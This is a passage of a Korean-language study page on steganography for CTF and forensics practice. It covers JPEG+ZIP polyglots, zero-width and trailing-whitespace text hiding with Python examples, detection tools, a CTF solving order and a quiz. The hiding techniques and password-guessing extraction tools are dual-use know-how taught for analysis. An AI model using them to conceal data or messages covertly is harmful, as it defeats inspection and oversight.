+000004e7: 031f b6a7 ffd9 504b 0304 1400 0000 0000  ......PK........</pre>
+    <p><code>unzip</code>이 "1261 extra bytes at beginning"이라고 경고하는 숫자는 JPEG의 크기(1261바이트)와 정확히 같고, 이 값이 ZIP이 시작되는 위치입니다. 마지막 <code>xxd</code>에서 <code>ff d9</code>(JPEG의 끝) 바로 뒤에 <code>50 4b 03 04</code>(ZIP 시작)가 이어집니다. 다음 방법으로 점검합니다.</p>
+    <ul>
+      <li><b>파일 크기 비교</b>: 해상도에 비해 지나치게 큰 파일은 의심합니다. 같은 사진의 다른 사본과도 비교합니다.</li>
+      <li><b>끝 표시 뒤의 길이</b>: JPEG는 마지막 <code>FF D9</code>(썸네일 때문에 여러 번 나올 수 있음, 2장), PNG는 <code>IEND</code> 뒤에 남은 바이트 수.</li>
+      <li><b>시그니처가 두 번 나오는지</b>: <code>binwalk image.jpg</code>, <code>binwalk -e</code>로 일괄 추출.</li>
+      <li><b>메타데이터 문자열</b>: <code>exiftool -a -G1 image.jpg</code> 또는 <code>strings -n 8</code>. 주석, 사용자 정의 필드, 낯선 청크 이름.</li>
+    </ul>
+
+    <h3 id="stego-text"><span class="num">8-4</span>공백과 제로폭 문자</h3>
+    <p>글자 안에 숨기는 방법은 도구가 필요 없어서 단순하고 눈에 띄지 않습니다. 대표적인 두 가지입니다.</p>
+    <ul>
+      <li><b>제로폭 문자(zero-width characters)</b>: 화면에서 폭이 0이라 안 보이는 유니코드 글자입니다. U+200B(ZERO WIDTH SPACE), U+200C(ZERO WIDTH NON-JOINER), U+200D(ZERO WIDTH JOINER), U+FEFF(BOM, ZERO WIDTH NO-BREAK SPACE). 두 글자를 0/1로 정해 문장 사이에 끼웁니다. UTF-8에서는 <code>E2 80 8B</code>, <code>E2 80 8C</code>, <code>E2 80 8D</code>, <code>EF BB BF</code>로 저장됩니다.</li>
+      <li><b>줄 끝 공백과 탭</b>: 줄 끝에 공백·탭을 붙여 비트를 만드는 방식입니다. 에디터는 줄 끝 공백을 보여 주지 않습니다. (SNOW 같은 도구가 이 방식입니다.)</li>
+    </ul>
+    <p>직접 만들고 되찾는 코드입니다. 눈에 보이는 글자 수와 실제 글자 수가 다르다는 점, <code>ascii()</code>로 출력하면 숨은 글자가 <code>​</code> 모양으로 드러난다는 점을 확인하세요.</p>
+<pre class="code"><span class="k">import</span> unicodedata
+
+BIT0, BIT1 = <span class="s">"​"</span>, <span class="s">"‌"</span>                       <span class="c"># 폭이 0인 글자 두 개를 비트 0/1로 쓴다</span>
+cover = <span class="s">"동아리 정기 모임은 금요일 6시입니다."</span>
+secret = <span class="s">"ok"</span>
+bits = <span class="s">""</span>.join(<span class="s">f"{b:08b}"</span> <span class="k">for</span> b <span class="k">in</span> secret.encode())
+hidden = cover[:<span class="num">6</span>] + <span class="s">""</span>.join(BIT1 <span class="k">if</span> b == <span class="s">"1"</span> <span class="k">else</span> BIT0 <span class="k">for</span> b <span class="k">in</span> bits) + cover[<span class="num">6</span>:]
+
+<span class="p">print</span>(<span class="s">"눈에 보이는 글자 수:"</span>, <span class="p">len</span>(cover), <span class="s">"| 실제 글자 수:"</span>, <span class="p">len</span>(hidden))
+<span class="p">print</span>(<span class="s">"같아 보이지만 같은가?"</span>, cover == hidden)
+<span class="p">print</span>(<span class="s">"ascii 표현:"</span>, ascii(hidden))
+<span class="p">print</span>(<span class="s">"의심 글자:"</span>, <span class="p">sorted</span>({<span class="s">f"U+{ord(c):04X} {unicodedata.name(c)}"</span> <span class="k">for</span> c <span class="k">in</span> hidden <span class="k">if</span> unicodedata.category(c) == <span class="s">"Cf"</span>}))
+
+found = <span class="s">""</span>.join(<span class="s">"1"</span> <span class="k">if</span> c == BIT1 <span class="k">else</span> <span class="s">"0"</span> <span class="k">for</span> c <span class="k">in</span> hidden <span class="k">if</span> c <span class="k">in</span> (BIT0, BIT1))
+<span class="p">print</span>(<span class="s">"복원:"</span>, <span class="p">bytes</span>(<span class="p">int</span>(found[i:i + <span class="num">8</span>], <span class="num">2</span>) <span class="k">for</span> i <span class="k">in</span> <span class="p">range</span>(<span class="num">0</span>, <span class="p">len</span>(found), <span class="num">8</span>)).decode())
+
+<span class="c"># 공백 방식(SNOW와 비슷): 줄 끝에 공백=0, 탭=1을 붙인다</span>
+lines = [<span class="s">"alpha line"</span>, <span class="s">"bravo line"</span>, <span class="s">"charlie line"</span>, <span class="s">"delta line"</span>, <span class="s">"echo line"</span>, <span class="s">"foxtrot line"</span>, <span class="s">"golf line"</span>, <span class="s">"hotel line"</span>]
+ws = <span class="s">""</span>.join(<span class="s">f"{b:08b}"</span> <span class="k">for</span> b <span class="k">in</span> <span class="s">b"A"</span>)                <span class="c"># 'A' = 01000001</span>
+snow = [ln + (<span class="s">" "</span> <span class="k">if</span> bit == <span class="s">"0"</span> <span class="k">else</span> <span class="s">"\t"</span>) <span class="k">for</span> ln, bit <span class="k">in</span> <span class="p">zip</span>(lines, ws)]
+<span class="p">print</span>(<span class="s">"\n줄 끝 공백/탭:"</span>, [<span class="p">repr</span>(l[-<span class="num">1</span>]) <span class="k">for</span> l <span class="k">in</span> snow])
+<span class="p">print</span>(<span class="s">"복원:"</span>, <span class="p">chr</span>(<span class="p">int</span>(<span class="s">""</span>.join(<span class="s">"0"</span> <span class="k">if</span> l[-<span class="num">1</span>] == <span class="s">" "</span> <span class="k">else</span> <span class="s">"1"</span> <span class="k">for</span> l <span class="k">in</span> snow), <span class="num">2</span>)))</pre>
+<pre class="output" data-run="false">눈에 보이는 글자 수: 21 | 실제 글자 수: 37
+같아 보이지만 같은가? False
+ascii 표현: '\ub3d9\uc544\ub9ac \uc815\uae30\u200b\u200c\u200c\u200b\u200c\u200c\u200c\u200c\u200b\u200c\u200c\u200b\u200c\u200b\u200c\u200c \ubaa8\uc784\uc740 \uae08\uc694\uc77c 6\uc2dc\uc785\ub2c8\ub2e4.'
+의심 글자: ['U+200B ZERO WIDTH SPACE', 'U+200C ZERO WIDTH NON-JOINER']
+복원: ok
+
+줄 끝 공백/탭: ["' '", "'\\t'", "' '", "' '", "' '", "' '", "' '", "'\\t'"]
+복원: A</pre>
+    <p>이 코드가 만든 파일(<code>zw.txt</code>, <code>snow.txt</code>)을 도구로 열어 보면 이렇게 보입니다.</p>
+<pre class="code" data-run="false">$ xxd -s 0x10 -l 32 zw.txt
+$ cat -et snow.txt</pre>
+<pre class="output" data-run="false">00000010: e280 8be2 808c e280 8ce2 808b e280 8ce2  ................
+00000020: 808c e280 8ce2 808c e280 8be2 808c e280  ................
+alpha line $
+bravo line^I$
+charlie line $
+delta line $
+echo line $
+foxtrot line $
+golf line $
+hotel line^I$</pre>
+    <p><code>xxd</code>에서 <code>e280 8b</code>, <code>e280 8c</code>가 반복되는 곳이 제로폭 문자입니다(한국어 글자는 <code>eb 8f 99</code>처럼 3바이트라 구분됩니다). <code>cat -et</code>(리눅스에서는 <code>cat -A</code>)는 줄 끝을 <code>$</code>, 탭을 <code>^I</code>로 보여 주므로 <b>줄마다 끝이 공백인지 탭인지</b> 한눈에 읽힙니다. 위 출력은 공백=0, 탭=1이라 <code>0100 0001</code> 즉 <code>A</code>가 됩니다.</p>
+    <div class="tip"><b>텍스트 파일이 이상할 때의 점검</b>① <code>wc -m</code>(글자 수)와 <code>wc -c</code>(바이트 수)가 한국어를 감안해도 안 맞는지 ② <code>xxd</code>로 <code>E2 80 8B</code> 같은 패턴 ③ 줄 끝 공백 ④ 한글·영문이 섞인 단어의 <b>동형 글자</b>(예: 키릴 문자 <code>а</code>가 라틴 <code>a</code>로 보이는 경우). 복사해서 붙여 넣으면 일부는 사라지므로, 원본 파일을 바이트로 봅니다.</div>
+
+    <h3 id="stego-detect"><span class="num">8-5</span>검출 도구와 풀이 순서</h3>
+    <p>숨은 데이터를 찾는 일을 <b>스테갈 분석(steganalysis)</b>이라고 합니다. 모든 방법을 한 도구로 잡을 수는 없으므로 파일 형식에 맞는 도구를 순서대로 씁니다.</p>
+    <div class="table-wrap"><table class="ref">
+      <tr><th>도구</th><th>용도</th><th>비고</th></tr>
+      <tr><td><code>file</code>, <code>xxd</code>, <code>strings</code></td><td>형식 판별, 헤더·끝부분, 읽을 수 있는 글자</td><td>항상 첫 단계</td></tr>
+      <tr><td><code>exiftool</code></td><td>메타데이터, 경고(꼬리 데이터)</td><td><code>-a -G1</code>로 모든 항목</td></tr>
+      <tr><td><code>binwalk</code> / <code>foremost</code></td><td>파일 속 파일 탐지와 추출</td><td><code>binwalk -e</code></td></tr>
+      <tr><td><code>pngcheck</code></td><td>PNG 청크·CRC 검사, 이상한 청크</td><td>PNG 구조 문제 확인</td></tr>
+      <tr><td><code>zsteg</code></td><td>PNG/BMP의 LSB 조합을 일괄 시험</td><td><code>-a</code>로 모든 조합</td></tr>
+      <tr><td>StegSolve, Aperi'Solve</td><td>채널·비트 평면, 색 필터, 프레임 비교</td><td>눈으로 이상 징후 찾기</td></tr>
+      <tr><td><code>steghide</code>, <code>stegseek</code></td><td>JPEG/BMP/WAV/AU 속 데이터 추출(<code>steghide extract -sf 파일</code>), 암호 후보 대입</td><td>암호가 비어 있는 경우도 시도</td></tr>
+      <tr><td>Audacity, Sonic Visualiser</td><td>스펙트로그램, 모스·DTMF, 좌우 채널 차이</td><td>오디오 문제의 시작</td></tr>
+    </table></div>
+    <p><b>풀이 순서(CTF)</b>를 한 번 정리합니다.</p>
+    <ol>
+      <li><b>메타데이터와 문자열</b>: <code>file</code> → <code>exiftool</code> → <code>strings -n 6</code> → <code>xxd</code>(끝부분). 여기서 끝나는 문제가 많습니다.</li>
+      <li><b>파일 속 파일</b>: <code>binwalk</code>로 시그니처가 다시 나오는지, 꼬리 데이터가 있는지 확인하고 추출합니다.</li>
+      <li><b>이미지 내용</b>: PNG/BMP면 <code>zsteg -a</code>와 비트 평면, JPEG면 <code>steghide extract -sf file -p ""</code>(빈 암호), 필요하면 힌트로 얻은 단어로 시도합니다.</li>
+      <li><b>오디오</b>: 스펙트로그램을 켜고, 파형이 모스 부호처럼 끊기는지, 좌우 채널 차이를 봅니다.</li>
+      <li><b>텍스트</b>: 제로폭 문자와 줄 끝 공백 점검, 동형 글자.</li>
+      <li><b>추출한 결과를 다시 1단계로</b>: 나온 파일이 또 다른 숨김의 시작일 수 있습니다(예: 압축 파일 안에 이미지).</li>
+    </ol>
+    <p><b>자주 하는 실수</b></p>
+    <ul>
+      <li>JPEG에 LSB 도구(PNG 전용)를 적용한다 → 도구가 지원하는 형식을 확인합니다.</li>
+      <li>이미지를 열어 스크린샷으로 분석한다 → 화면 캡처는 픽셀을 바꿉니다. 원본 파일을 도구에 넣습니다.</li>
+      <li>이미지 편집기로 열어서 저장한다 → 꼬리 데이터와 비공개 청크가 사라지고 해시도 바뀝니다(1장). 읽기 전용 사본을 씁니다.</li>
+      <li>"숨은 것이 없다"고 결론 낸다 → 방법을 다 확인하지 않았다면 "찾지 못했다"라고 씁니다. 검출은 부정을 증명하지 못합니다.</li>
+      <li>비밀번호를 무작정 대입한다 → 문제의 힌트(이름, 파일 이름, 주석)부터 후보를 만듭니다.</li>
+    </ul>
+    <p><a href="/study/ctf?category=STEGO">관련 CTF 스테가노그래피 문제에서 가상 자료 분석하기</a></p>
+
+    <div class="quiz">
+      <h4>✅ 확인 문제</h4>
+      <details><summary>Q1. LSB 삽입으로 숨긴 PNG 이미지를 JPEG로 다시 저장하면 어떻게 되나요?</summary><span class="ans">숨긴 메시지가 손상되거나 사라진다</span> — JPEG의 손실 압축이 픽셀 값을 바꾸기 때문입니다. LSB는 PNG·BMP·WAV처럼 무손실 형식에서 씁니다.</details>
+      <details><summary>Q2. PNG 파일 크기가 이상하게 큽니다. <code>IEND</code> 청크 뒤에 무엇이 있는지 확인하려면?</summary><span class="ans">xxd로 파일 끝부분을 보거나 exiftool의 "Trailer data after PNG IEND chunk" 경고, 청크 파서로 IEND 뒤 바이트 수를 확인</span> — 뷰어는 IEND에서 읽기를 멈추므로 뒤의 데이터는 그림에 영향이 없습니다.</details>
+      <details><summary>Q3. 텍스트 파일의 글자 수가 눈에 보이는 것보다 많습니다. 어떤 가능성을 확인하나요?</summary><span class="ans">제로폭 문자(U+200B, U+200C 등)가 숨어 있을 가능성</span> — <code>xxd</code>로 <code>E2 80 8B</code> 같은 바이트 패턴을 찾거나 코드로 유니코드 범주(Cf)를 검사합니다.</details>
+      <details><summary>Q4. <code>holiday.jpg</code>가 이미지로도 열리고 <code>unzip</code>으로도 열립니다. 어떻게 가능한가요?</summary><span class="ans">JPEG 끝 마커(FF D9) 뒤에 ZIP을 이어 붙인 폴리글롯이기 때문</span> — 이미지 뷰어는 앞부분을, unzip은 파일 끝의 중앙 디렉터리를 읽어 서로 방해하지 않습니다.</details>
+    </div>
+    <div class="tip"><b>🧩 8장 미니 과제</b>① 위 LSB 코드에서 메시지를 <b>G 채널</b>에 넣도록 <code>channel</code> 값을 바꾸고, 다른 채널로 읽으면 어떤 값이 나오는지 비교하세요. ② <code>g_chunk</code>의 코드를 바꿔 <code>IEND</code> 뒤에 ZIP 바이트를 붙인 PNG를 만들고 <code>unzip -l</code>로 열어 보세요. ③ <a href="/study/ctf?category=STEGO">STEGO 분야의 CTF 문제</a> 하나를 골라 8-5의 순서(메타데이터 → 파일 속 파일 → 이미지 내용)에 따라 풀고, 어느 단계에서 답이 나왔는지 기록합니다. 막히면 <a href="/study/ctf?category=FORENSICS">FORENSICS 분야</a>의 시그니처·카빙 문제로 돌아가 2장을 다시 봅니다.</div>
+    <label class="done-check"><input type="checkbox" data-done="stego"> 8장 완료</label>
+  </section>
+</div>
